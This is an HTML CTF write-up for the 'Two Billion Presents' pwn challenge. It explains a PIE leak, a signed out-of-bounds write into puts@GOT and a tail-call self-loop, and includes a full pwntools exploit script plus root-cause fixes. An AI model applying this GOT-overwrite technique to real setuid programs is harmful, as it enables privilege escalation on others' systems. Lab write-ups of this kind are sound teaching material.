@@ -1,0 +1,378 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Two Billion Presents &mdash; Advent of Pwn 2026, Day 04</title>
+<style>
+  :root{
+    --bg:#06070a;
+    --panel:#0d0f14;
+    --panel2:#101319;
+    --text:#e9eaee;
+    --muted:#8d94a1;
+    --hair:rgba(255,255,255,.08);
+    --red:#e5565b;
+    --green:#54c98a;
+    --gold:#e8c268;
+    --ice:#7fd1e6;
+    --mono:"Cascadia Mono",Consolas,"SF Mono",Menlo,monospace;
+    --sans:"Segoe UI",system-ui,Roboto,Helvetica,Arial,sans-serif;
+    --serif:"Hoefler Text",Georgia,"Times New Roman",serif;
+  }
+  *{box-sizing:border-box;margin:0}
+  html{scrollbar-width:thin;scrollbar-color:rgba(132,209,230,.5) transparent}
+  body{background:var(--bg);color:var(--text);font:15px/1.65 var(--sans);
+    padding:22px 16px 48px;position:relative;overflow-x:hidden}
+  body::before{content:"";position:fixed;inset:0;z-index:-1;
+    background:
+      radial-gradient(640px 300px at 78% -8%, rgba(84,201,138,.09), transparent 70%),
+      radial-gradient(560px 320px at 10% -4%, rgba(127,209,230,.07), transparent 70%),
+      radial-gradient(1px 1px at 20% 30%, rgba(255,255,255,.6), transparent),
+      radial-gradient(1px 1px at 70% 18%, rgba(255,255,255,.45), transparent),
+      radial-gradient(1px 1px at 42% 12%, rgba(255,255,255,.5), transparent),
+      radial-gradient(1px 1px at 88% 40%, rgba(255,255,255,.4), transparent),
+      radial-gradient(1px 1px at 33% 52%, rgba(255,255,255,.35), transparent),
+      radial-gradient(1px 1px at 60% 62%, rgba(255,255,255,.3), transparent);}
+  .frame{max-width:820px;margin:0 auto}
+
+  .topbar{display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;row-gap:6px;
+    font:11px var(--mono);letter-spacing:2px;text-transform:uppercase;color:var(--muted);
+    padding:0 2px 12px;border-bottom:1px solid var(--hair)}
+  .topbar .flake{color:var(--ice)}
+  .topbar .solved{color:var(--green)}
+
+  .hero{padding:40px 2px 8px}
+  .kicker{font:11px var(--mono);letter-spacing:3px;text-transform:uppercase;color:var(--gold);margin-bottom:14px}
+  h1{font:600 52px/1.02 var(--serif);letter-spacing:.5px}
+  h1 .glow{color:#fff;text-shadow:0 0 22px rgba(127,209,230,.45),0 0 44px rgba(84,201,138,.2)}
+  .cane{height:4px;border-radius:4px;margin:18px 0 0;max-width:230px;
+    background:repeating-linear-gradient(45deg,var(--red) 0 9px,#f3f5f7 9px 18px)}
+  .tagline{color:var(--muted);font-style:italic;margin-top:14px}
+  .meta{display:flex;gap:22px;flex-wrap:wrap;margin-top:18px;font:12px var(--mono);color:var(--muted)}
+  .meta b{color:var(--text);font-weight:600}
+  .meta .s{color:var(--gold)}
+
+  .card{background:var(--panel);border:1px solid var(--hair);border-radius:14px;padding:18px 20px;margin-top:16px}
+  .lead b{color:var(--gold)}
+
+  .sec{display:flex;align-items:baseline;gap:12px;margin:38px 0 4px}
+  .sec .no{font:700 13px var(--mono);color:var(--red)}
+  .sec .flake{color:var(--ice);font-size:12px}
+  .sec h2{font:700 13px var(--sans);letter-spacing:2.5px;text-transform:uppercase;color:var(--text)}
+  .sec .rule{flex:1;height:1px;background:var(--hair);align-self:center}
+
+  p{margin:10px 0}
+  h3{font:700 12px var(--sans);letter-spacing:1px;text-transform:uppercase;color:var(--muted);margin:16px 0 4px}
+  ul{margin:8px 0 6px 20px}
+  li{margin:5px 0}
+  em{color:var(--text)}
+
+  code{font:12.5px var(--mono);background:rgba(127,209,230,.12);color:var(--ice);border-radius:5px;padding:1px 6px}
+  pre.code{background:var(--panel2);border:1px solid var(--hair);border-radius:10px;
+    padding:14px 16px;margin:12px 0;overflow-x:auto;font:12.5px/1.6 var(--mono);color:#dfe3e9;white-space:pre}
+  pre.code code{background:none;padding:0;color:inherit}
+  pre.code .c{color:#7c8698}
+  pre.code .o{color:var(--gold)}
+  pre.code .g{color:var(--green)}
+  pre.code .r{color:var(--red)}
+  .danger{color:var(--red)}
+
+  .tblwrap{overflow-x:auto;-webkit-overflow-scrolling:touch;margin-top:4px}
+  table{border-collapse:collapse;width:100%;font-size:13.5px}
+  th{text-align:left;font:600 10.5px var(--mono);letter-spacing:1.5px;text-transform:uppercase;
+    color:var(--muted);padding:10px 14px;border-bottom:1px solid var(--hair)}
+  td{padding:10px 14px;border-bottom:1px solid var(--hair);vertical-align:top}
+  tr:last-child td{border-bottom:none}
+  td:first-child{font:700 12px var(--mono);color:var(--ice);white-space:nowrap}
+
+  .callout{display:flex;gap:12px;align-items:flex-start}
+  .callout .mk{font-size:18px;line-height:1.3;flex:none}
+  .callout.good{border-color:rgba(84,201,138,.3)}
+  .callout.warn{border-color:rgba(229,86,91,.3)}
+  .callout b{color:var(--gold)}
+  .callout.warn b{color:var(--red)}
+
+  .term{background:#04050a;border:1px solid var(--hair);border-radius:10px;padding:14px 16px;margin-top:12px;
+    font:12.5px/1.75 var(--mono);color:#cdd3dc}
+  .term .flag{color:var(--green);text-shadow:0 0 14px rgba(84,201,138,.4)}
+
+  .foot{margin-top:46px;padding-top:14px;border-top:1px solid var(--hair);
+    display:flex;justify-content:space-between;flex-wrap:wrap;row-gap:6px;
+    font:10.5px var(--mono);letter-spacing:1.5px;text-transform:uppercase;color:var(--muted)}
+  .foot .flake{color:var(--ice)}
+  .topbar a,.foot a{color:inherit;text-decoration:none;border-bottom:1px solid transparent}
+  .topbar a:hover,.foot a:hover{color:var(--ice);border-color:rgba(127,209,230,.5)}
+
+  @media (max-width:520px){
+    h1{font-size:40px}
+    .meta{gap:14px}
+    th,td{padding:9px 10px}
+    .hero{padding:30px 2px 6px}
+  }
+  @media print{
+    body::before{display:none}
+    .card,.term,pre.code{background:#fff;color:#111;border-color:#ccc}
+    body{background:#fff;color:#111}
+  }
+</style>
+</head>
+<body>
+<div class="frame">
+
+  <div class="topbar">
+    <span><span class="flake">&#10052;</span> <a href="index.html">Advent of Pwn &middot; 2026</a></span>
+    <span>Day 04 &middot; <span class="solved">Solved</span></span>
+  </div>
+
+  <div class="hero">
+    <div class="kicker">CTF Writeup</div>
+    <h1><span class="glow">Two Billion Presents</span></h1>
+    <div class="cane"></div>
+    <p class="tagline">You cannot count to two billion. So make the GOT count for you.</p>
+    <div class="meta">
+      <span><span class="s">&#10052;</span> Class <b>pwn / PIE / GOT overwrite</b></span>
+      <span><span class="s">&#10052;</span> Date <b>2026-12-04</b></span>
+    </div>
+  </div>
+
+  <div class="card callout">
+    <span class="mk">&#127877;</span>
+    <div class="lead"><b>In one line.</b> A setuid-root menu program has a <code>win()</code> that reads
+    <code>/flag</code> only when the counter <code>delivered</code> equals exactly two billion. &ldquo;Plan a
+    stop&rdquo; leaks the PIE base and gives a <em>signed</em> out-of-bounds write (<code>index &gt;= 4</code>
+    rejected, no lower bound), so a negative index writes into the GOT. <code>deliver_present</code> ends in
+    <code>jmp puts@plt</code>, a <em>tail call</em>: point <code>puts@GOT</code> back at
+    <code>deliver_present</code> and each jump lands straight back at its top - a full-speed loop that pumps
+    the counter to its cap. Then point <code>puts@GOT</code> at <code>win</code> and deliver once more.
+    <b style="color:var(--text)">Root cause:</b> a signed index with only an upper bound, plus a tail-jump
+    through a writable GOT entry.</div>
+  </div>
+
+  <div class="sec"><span class="no">01</span><span class="flake">&#10052;</span><h2>Recon</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>A single setuid-root binary and a root-only flag:</p>
+    <div class="tblwrap"><table>
+      <thead><tr><th>Property</th><th>Value</th></tr></thead>
+      <tbody>
+        <tr><td>/challenge/deliver</td><td><span class="danger">setuid root</span>, PIE, NX, <span class="danger">no stack canary</span>, <span class="danger">Partial RELRO</span> (GOT writable)</td></tr>
+        <tr><td>/flag</td><td>root-readable only (0400), 61 bytes</td></tr>
+        <tr><td>ASLR</td><td>full - so an infoleak is needed</td></tr>
+      </tbody>
+    </table></div>
+    <p>The menu points straight at the loop. The flavour text: &ldquo;<em>Two billion of them are still
+    waiting</em>.&rdquo; The counter is the whole challenge, and the instruction that matters turns out to be
+    the last one in <code>deliver_present</code>.</p>
+<pre class="code">1) Deliver a present
+2) Load the sleigh
+3) Feed the reindeer
+4) Check the list
+5) Plan a stop
+6) Fly the route</pre>
+  </div>
+
+  <div class="sec"><span class="no">02</span><span class="flake">&#10052;</span><h2>The goal: win() wants exactly two billion</h2><span class="rule"></span></div>
+  <div class="card">
+    <p><code>win()</code> is never called by the program, and even if you reach it, it gates on
+    <code>delivered == 0x77359400</code> (2,000,000,000) - re-checked before the open, the read, the write
+    and the exit. Any miscount hits <code>crash_sleigh</code> (a bare <code>ud2</code>):</p>
+<pre class="code">&lt;win&gt;:
+  1228: mov  rax,[rip+..]   <span class="c"># delivered</span>
+  122f: <span class="o">cmp  rax,0x77359400</span>  <span class="c"># == 2e9 ?</span>
+  1235: jne  crash
+  1242: call open@plt       <span class="c"># open("/flag", 0)</span>
+  1249: js   crash
+  ...   cmp delivered,0x77359400 ; jne crash
+  1265: call read@plt
+  ...   cmp delivered,0x77359400 ; jne crash
+  128d: call write@plt      <span class="o"># write(1, buf, n)  -&gt; flag to stdout</span>
+  ...   cmp delivered,0x77359400 ; jne crash
+  12a8: call _exit@plt</pre>
+    <p>The only thing that moves <code>delivered</code> is <code>deliver_present</code>, which caps itself
+    at two billion and - crucially - reaches <code>puts</code> by a <em>tail jump</em>:</p>
+<pre class="code">&lt;deliver_present&gt;:
+  1320: mov  rax,[rip+..]        <span class="c"># delivered</span>
+  1327: cmp  rax,0x773593ff      <span class="c"># 2e9 - 1</span>
+  132d: ja   1336               <span class="c"># at cap: skip the increment</span>
+  132f: inc  QWORD PTR [rip+..]  <span class="c"># delivered++</span>
+  1336: lea  rdi,[rip+..]
+  133d: <span class="o">jmp  1040 &lt;puts@plt&gt;</span>     <span class="c"># TAIL CALL, not `call`</span></pre>
+    <p>The cap means <code>delivered</code> saturates at exactly <code>0x77359400</code> and never
+    overshoots - so I only have to push <em>past</em> two billion and the cap pins it there. The menu's own
+    turn limit is 21,600, and each turn delivers at most one present, so counting honestly is about five
+    orders of magnitude short.</p>
+  </div>
+
+  <div class="sec"><span class="no">03</span><span class="flake">&#10052;</span><h2>Two bugs: a leak and a signed write into the GOT</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>&ldquo;Plan a stop&rdquo; (item 5) first prints each elf with <code>%p %s</code>. The first
+    <code>%p</code> is <code>load_sleigh</code>'s runtime address, so <code>base = leak - 0x12c0</code> - PIE
+    defeated. Then it reads an index and a value and writes them into the <code>route</code> array:</p>
+<pre class="code">  1588: call scanf@plt          <span class="c"># scanf("%d", &amp;index)</span>
+  15a0: cmp  DWORD PTR [rsp],0x4
+  15a4: <span class="r">jge  &lt;Naughty&gt;</span>            <span class="c"># reject index &gt;= 4  (SIGNED, no lower bound)</span>
+  15bb: lea  rdi,[rip+..]        <span class="c"># "%lx"</span>
+  15ca: call scanf@plt          <span class="c"># scanf("%lx", &amp;value)   -- HEX</span>
+  15e7: mov  rax,[rsp+0x8]       <span class="c"># value</span>
+  15ec: <span class="o">movsxd rcx,DWORD PTR [rsp]</span>  <span class="c"># index, sign-extended</span>
+  15f0: lea  rdx,[rip+..]        <span class="c"># 4080 &lt;route&gt;</span>
+  15f7: <span class="o">mov  QWORD PTR [rdx+rcx*8],rax</span>  <span class="c"># route[index] = value</span></pre>
+    <p>The only bound is <code>jge 0x4</code> - a <em>signed</em> upper bound. A negative index passes, and
+    <code>movsxd</code> sign-extends it, so <code>route[index]</code> writes <em>before</em> the array. With
+    <code>route</code> at <code>0x4080</code> and <code>puts@GOT</code> at <code>0x4008</code>:</p>
+<pre class="code">index = (0x4008 - 0x4080) / 8 = <span class="o">-15</span>
+route[-15] == puts@GOT</pre>
+    <div class="callout warn" style="margin-top:12px;padding:0;border:none">
+      <span class="mk" style="font-size:15px">&#10071;</span>
+      <div style="font-size:13.5px;color:var(--muted)">Two traps that cost me time: the value is parsed with
+      <code>%lx</code>, so it must be sent as <em>hex</em> (a decimal address parses to garbage), and the write
+      only runs when that scanf returns exactly 1.</div>
+    </div>
+  </div>
+
+  <div class="sec"><span class="no">04</span><span class="flake">&#10052;</span><h2>A tail-call turned into a loop</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>Because <code>deliver_present</code> ends in <code>jmp puts@plt</code>, and <code>puts@plt</code> is
+    just <code>jmp [puts@GOT]</code>, overwriting <code>puts@GOT</code> with the address of
+    <code>deliver_present</code> makes the tail-jump land right back at its top:</p>
+<pre class="code">deliver_present: ... inc delivered ; <span class="o">jmp puts@plt</span>
+puts@plt:        <span class="o">jmp [puts@GOT]</span>   <span class="c"># == deliver_present</span>
+   -&gt; inc delivered ; jmp -&gt; inc delivered ; jmp -&gt; ...</pre>
+    <p>These are <code>jmp</code>s, not <code>call</code>s, so nothing is pushed - the stack stays flat and
+    it spins at full CPU speed, one increment per iteration: a single <code>jmp</code> looping in place. By
+    itself it would hang forever, but every turn arms <code>alarm(1)</code>, and the handler longjmps back to
+    the menu:</p>
+<pre class="code">&lt;on_alarm&gt;:
+  1651: lea  rdi,[rip+..]   <span class="c"># 40c0  (the sigjmp_buf)</span>
+  1658: mov  esi,0x1
+  165d: call siglongjmp@plt <span class="c"># resume at the sigsetjmp in main</span>
+
+&lt;main&gt;:
+  1418: call __sigsetjmp@plt   <span class="c"># longjmp resumes right here</span>
+  141d: cmp turns,0x545f ; ja exit
+  144c: <span class="o">jmp  1468</span>              <span class="c"># jumps PAST `call deliver_present`</span>
+  1450: call deliver_present   <span class="c"># only reached via menu choice 1</span>
+  1468: inc turns ; <span class="o">alarm(1)</span> ; print menu ; scanf choice</pre>
+    <p>So &ldquo;Deliver a present&rdquo; starts the self-loop; one second later <code>SIGALRM</code> fires,
+    <code>on_alarm</code> longjmps back to <code>0x1418</code>, and the resume path <em>skips</em>
+    <code>deliver_present</code> and re-arms the alarm before reprinting the menu. Each Deliver is a
+    one-second burst of full-speed pumping that returns cleanly to the prompt - about 4.1e8 per burst on the
+    workspace, so five or six bursts saturate the counter at two billion.</p>
+  </div>
+
+  <div class="sec"><span class="no">05</span><span class="flake">&#10052;</span><h2>The exploit</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>One Plan leaks the base and arms the self-loop; a handful of Delivers pump the counter to its cap; a
+    second Plan swaps <code>puts@GOT</code> to <code>win</code>; one final Deliver tail-jumps into
+    <code>win()</code> with <code>delivered == 2e9</code>.</p>
+<pre class="code">from pwn import *
+context.arch = 'amd64'
+LOAD, WIN, DELIVER = 0x12c0, 0x1220, 0x1320
+ROUTE, PUTS_GOT = 0x4080, 0x4008
+IDX = (PUTS_GOT - ROUTE) // 8          <span class="c"># -15</span>
+MENU = b'6) Fly the route'
+
+def plan(p, idx, val):                 <span class="c"># value sent as HEX (%lx)</span>
+    p.sendline(b'5'); p.recvuntil(b'Stop number: ')
+    p.sendline(str(idx).encode()); p.recvuntil(b'Elf address: ')
+    p.sendline(format(val &amp; (2**64-1), 'x').encode())
+    p.recvuntil(MENU)
+
+p = process('/challenge/deliver')
+p.recvuntil(MENU)
+
+<span class="c"># leak base from the first %p AND arm puts@GOT = deliver_present</span>
+p.sendline(b'5'); head = p.recvuntil(b'Stop number: ')
+base = int(re.search(rb'0x([0-9a-f]+)', head).group(1), 16) - LOAD
+p.sendline(str(IDX).encode()); p.recvuntil(b'Elf address: ')
+p.sendline(format(base + DELIVER, 'x').encode())
+
+for _ in range(7):                     <span class="c"># each ~1s burst pumps ~4.1e8; 7 saturates 2e9</span>
+    p.sendline(b'1'); p.recvuntil(MENU)
+
+plan(p, IDX, base + WIN)               <span class="o"># puts@GOT = win</span>
+p.sendline(b'1')                       <span class="c"># deliver_present -&gt; jmp puts@plt -&gt; win()</span>
+print(p.recvall(timeout=12).decode(errors='replace'))</pre>
+    <div class="term">&gt; <span class="flag">pwn.college{&hellip;}</span></div>
+    <div class="callout warn" style="margin-top:12px;padding:0;border:none">
+      <span class="mk" style="font-size:15px">&#10071;</span>
+      <div style="font-size:13.5px;color:var(--muted)">The recv trap: after the final Deliver there is a stale
+      <code>\n&gt; </code> prompt in the buffer, so a plain <code>recv()</code> returns those three bytes before
+      <code>win</code>'s output arrives. <code>recvall()</code> reads through to EOF (<code>win</code> ends in
+      <code>_exit(0)</code>) and captures the flag.</div>
+    </div>
+  </div>
+
+  <div class="sec"><span class="no">06</span><span class="flake">&#10052;</span><h2>Red herrings and dead ends</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>Several plausible paths went nowhere before the GOT self-loop fell out. Each was the &ldquo;obvious&rdquo;
+    first idea:</p>
+    <ul>
+      <li><b style="color:var(--gold)">&ldquo;<code>win</code> is unreachable, so this must be code execution.&rdquo;</b>
+      You cannot count to two billion honestly (turn cap 21,600), and the write cannot touch
+      <code>delivered</code> (below), so the first conclusion was that <code>win</code> is a dead end and the
+      goal is a root shell. Wrong: <code>win</code> is reachable, you just make the program do the counting.</li>
+      <li><b style="color:var(--gold)">A libc leak in &ldquo;Plan a stop&rdquo;.</b> It prints
+      <code>%p %s</code> per elf. The <code>%p</code> is a real PIE leak, but the <code>%s</code> arguments are
+      <em>static</em> <code>lea</code> loads of the built-in names, not live GOT or libc pointers. There is no
+      libc leak in the binary, so every ret2libc / one-gadget plan is dead on arrival - the binary never drops
+      privilege and only needs <code>win</code>.</li>
+      <li><b style="color:var(--gold)">Overwriting <code>delivered</code> directly.</b> It lives at
+      <code>route + 0x30</code> (index 6), and the handler rejects any <code>index &gt;= 4</code>, so index 6 is
+      &ldquo;Naughty&rdquo;; no negative index reaches it either, since <code>delivered</code> sits <em>above</em>
+      <code>route</code>.</li>
+      <li><b style="color:var(--gold)">A ROP chain out of &ldquo;Fly the route&rdquo;.</b> &ldquo;Fly&rdquo;
+      calls <code>route[0..3]</code> back to back, which looks like a four-gadget chain. With no libc leak, no
+      <code>/bin/sh</code> pointer, and <code>win</code> still demanding two billion regardless, it was the
+      wrong finish.</li>
+      <li><b style="color:var(--gold)">The <code>%lx</code> trap.</b> The value is read with <code>%lx</code>,
+      not <code>%ld</code>. Sending an address as a decimal string parses to hex garbage, so early writes landed
+      wrong values and the GOT entry pointed somewhere random. It looked like a broken write primitive; it was
+      the wrong number base.</li>
+      <li><b style="color:var(--gold)">&ldquo;The self-loop traps the process forever.&rdquo;</b> Once
+      <code>puts@GOT = deliver_present</code> the loop never returns, which looks fatal. But <code>on_alarm</code>
+      <code>siglongjmp</code>s to the <code>sigsetjmp</code> in <code>main</code>, and that resume path jumps
+      <em>past</em> the <code>call deliver_present</code> and re-arms <code>alarm(1)</code> - the anti-idle timer
+      is exactly what lets you interleave bursts of the loop with menu actions.</li>
+    </ul>
+    <p>Two debugging-only ones: reading the GOT back through <code>/proc/&lt;pid&gt;/mem</code> gave misleading
+    &ldquo;unchanged&rdquo; values (gdb was the reliable oracle), and the final step looked like a failure
+    because a plain <code>recv()</code> returned the stale <code>\n&gt; </code> prompt before <code>win</code>'s
+    output arrived (<code>recvall()</code> fixed it).</p>
+  </div>
+
+  <div class="sec"><span class="no">07</span><span class="flake">&#10052;</span><h2>Root cause and fix</h2><span class="rule"></span></div>
+  <div class="card">
+    <p>The write primitive is a signed array index guarded only by an upper bound. Sign-extension turns any
+    negative index into a write <em>before</em> <code>route</code>, and the GOT sits just below it, so
+    <code>route[-15]</code> is <code>puts@GOT</code>. Partial RELRO leaves the GOT writable and the
+    <code>%p</code> leak supplies the addresses. What makes it elegant is that <code>deliver_present</code>
+    reaches <code>puts</code> by a <em>tail jump</em> through that entry: pointing the slot back at
+    <code>deliver_present</code> makes a loop, pointing it at <code>win</code> makes the call. The same
+    writable slot is both the pump and the finish.</p>
+    <h3>Fix</h3>
+    <ul>
+      <li>Bound the index on <em>both</em> sides (<code>index &lt; 0 || index &gt;= 4</code>), or use an
+      unsigned comparison. The single signed <code>jge</code> is the whole primitive.</li>
+      <li>Build with <span class="danger">Full RELRO</span> so the GOT is read-only; the
+      <code>puts@GOT</code> overwrite then faults instead of redirecting control.</li>
+      <li>Do not leak raw pointers with <code>%p</code>.</li>
+    </ul>
+  </div>
+
+  <div class="card callout warn">
+    <span class="mk">&#10054;</span>
+    <div><b>Alternatives.</b> You can set <code>route[0] = win</code> and use &ldquo;Fly the route&rdquo; to
+    call it - but <code>win</code> still demands two billion, so you must pump regardless; routing through
+    <code>puts@GOT</code> lets the one mechanism both pump and finish. <code>delivered</code> itself sits at
+    index 6, which the <code>index &gt;= 4</code> check rejects, so it can only be moved through
+    <code>deliver_present</code>.</div>
+  </div>
+
+  <div class="foot">
+    <span><span class="flake">&#10052;</span> Two Billion Presents &middot; <a href="index.html">Advent of Pwn 2026</a> &middot; Day 04</span>
+  </div>
+
+</div>
+</body>
+</html>
